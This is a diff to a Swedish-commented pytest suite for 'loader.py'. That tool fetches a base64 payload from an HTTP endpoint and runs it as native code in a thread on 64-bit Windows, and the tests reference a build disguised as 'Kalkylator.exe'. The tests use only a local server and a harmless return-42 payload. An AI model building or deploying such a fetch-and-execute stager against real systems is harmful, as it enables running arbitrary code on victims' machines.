@@ -1,8 +1,9 @@
-"""Tester för loader.py: requests mot endpointen, JSON och base64, adressen, körningen."""
+"""Tester för loader.py: requests mot endpointen, JSON och base64, adressen, körningen, hjälpmenyn."""
 
 import base64
 import json
 import socket
+import subprocess
 import sys
 import threading
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
@@ -13,11 +14,11 @@ import pytest
 ROOT = Path(__file__).resolve().parents[1]
 sys.path.insert(0, str(ROOT))
 
-import build_loader  # noqa: E402
 import endpoint_server  # noqa: E402
+import identity  # noqa: E402
 import loader  # noqa: E402
 
-DEMO = build_loader.demo_payload_bytes()
+DEMO = endpoint_server.DEMO_PAYLOAD
 RET_42 = b"\xb8\x2a\x00\x00\x00\xc3"  # mov eax, 42; ret: körbar kod som bara returnerar 42
 
 
@@ -98,13 +99,24 @@ def test_fetch_refuses_an_endpoint_that_does_not_answer():
         loader.fetch(f"http://127.0.0.1:{port}/payload")
 
 
+def test_endpoint_file_is_next_to_the_script():
+    assert loader.endpoint_file() == Path(loader.__file__).resolve().with_name("endpoint.txt")
+
+
+def test_endpoint_file_is_next_to_the_program_when_it_is_built(tmp_path, monkeypatch):
+    # PyInstaller sätter sys.frozen och pekar sys.executable på den byggda exe-filen.
+    monkeypatch.setattr(sys, "frozen", True, raising=False)
+    monkeypatch.setattr(sys, "executable", str(tmp_path / "Kalkylator.exe"))
+    assert loader.endpoint_file() == (tmp_path / "Kalkylator.exe").resolve().with_name("endpoint.txt")
+
+
 def test_endpoint_address_is_the_argument():
     assert loader.endpoint_address("http://10.0.0.5:8000/payload") == "http://10.0.0.5:8000/payload"
 
 
-def test_endpoint_address_is_the_first_line_of_the_file_beside_the_loader(tmp_path, monkeypatch):
+def test_endpoint_address_is_the_first_line_of_the_file_beside_the_program(tmp_path, monkeypatch):
     path = tmp_path / "endpoint.txt"
-    monkeypatch.setattr(loader, "ENDPOINT_FILE", path)
+    monkeypatch.setattr(loader, "endpoint_file", lambda: path)
     # Anteckningars tecken i början av filen, radslut från Windows och en andra rad
     path.write_text("\ufeffhttp://10.0.0.5:8000/payload\r\n\nhttp://10.0.0.9:8000/payload\r\n",
                     encoding="utf-8")
@@ -112,7 +124,7 @@ def test_endpoint_address_is_the_first_line_of_the_file_beside_the_loader(tmp_pa
 
 
 def test_endpoint_address_without_a_file(tmp_path, monkeypatch):
-    monkeypatch.setattr(loader, "ENDPOINT_FILE", tmp_path / "endpoint.txt")
+    monkeypatch.setattr(loader, "endpoint_file", lambda: tmp_path / "endpoint.txt")
     with pytest.raises(loader.LoaderError, match="No address"):
         loader.endpoint_address(None)
 
@@ -120,7 +132,7 @@ def test_endpoint_address_without_a_file(tmp_path, monkeypatch):
 def test_endpoint_address_with_an_empty_file(tmp_path, monkeypatch):
     path = tmp_path / "endpoint.txt"
     path.write_text("   \n", encoding="utf-8")
-    monkeypatch.setattr(loader, "ENDPOINT_FILE", path)
+    monkeypatch.setattr(loader, "endpoint_file", lambda: path)
     with pytest.raises(loader.LoaderError, match="is empty"):
         loader.endpoint_address(None)
 
@@ -142,14 +154,37 @@ def test_main_fetches_first_and_says_what_stops_it(answers, capsys):
     table["/payload"] = payload_answer(DEMO)
     assert loader.main([f"{address}/payload"]) == 1
     out, err = capsys.readouterr()
+    assert out.startswith("       N\n") and identity.banner() in out  # bannern först
     assert f"[INFO ] GET {address}/payload" in out
     assert "[ OK  ] Payload from the endpoint: 296 bytes" in out
     assert "[FAIL ] The loader runs on 64-bit Windows only." in err
 
 
-@pytest.mark.skipif(sys.platform != "win32", reason="kräver Windows")
-def test_main_runs_what_the_endpoint_answers_on_windows(answers, capsys):
+def test_the_script_runs_from_any_folder(tmp_path, answers):
     address, table = answers
-    table["/payload"] = payload_answer(RET_42)
-    assert loader.main([f"{address}/payload"]) == 0
-    assert "[ OK  ] The payload thread has ended with code 42" in capsys.readouterr().out
+    table["/payload"] = payload_answer(RET_42)  # sex bytes som bara returnerar 42, på alla system
+    result = subprocess.run([sys.executable, str(ROOT / "loader.py"), f"{address}/payload"],
+                            cwd=tmp_path, capture_output=True, text=True, timeout=60)
+    assert identity.banner() in result.stdout and "\x1b" not in result.stdout
+    assert f"[INFO ] GET {address}/payload" in result.stdout
+    assert "[ OK  ] Payload from the endpoint: 6 bytes" in result.stdout
+    if sys.platform == "win32":
+        assert result.returncode == 0
+        assert "[ OK  ] The payload thread has ended with code 42" in result.stdout
+    else:
+        assert result.returncode == 1
+        assert "[FAIL ] The loader runs on 64-bit Windows only." in result.stderr
+
+
+def test_version_has_no_banner_and_the_help_menu_has_it(capsys, monkeypatch):
+    monkeypatch.delenv("COLUMNS", raising=False)
+    result = subprocess.run([sys.executable, str(ROOT / "loader.py"), "--version"],
+                            capture_output=True, text=True, timeout=60)
+    assert (result.returncode, result.stdout) == (0, f"loader.py {identity.VERSION}\n")
+    monkeypatch.setattr(sys, "argv", [str(ROOT / "loader.py"), "--help"])  # programnamnet i hjälpmenyn
+    with pytest.raises(SystemExit) as stop:
+        loader.main(["--help"])
+    out = capsys.readouterr().out
+    assert stop.value.code == 0 and "\x1b" not in out
+    assert out.startswith("usage: loader.py") and identity.banner() in out
+    assert "python loader.py http://127.0.0.1:8000/payload" in out and "endpoint.txt" in out
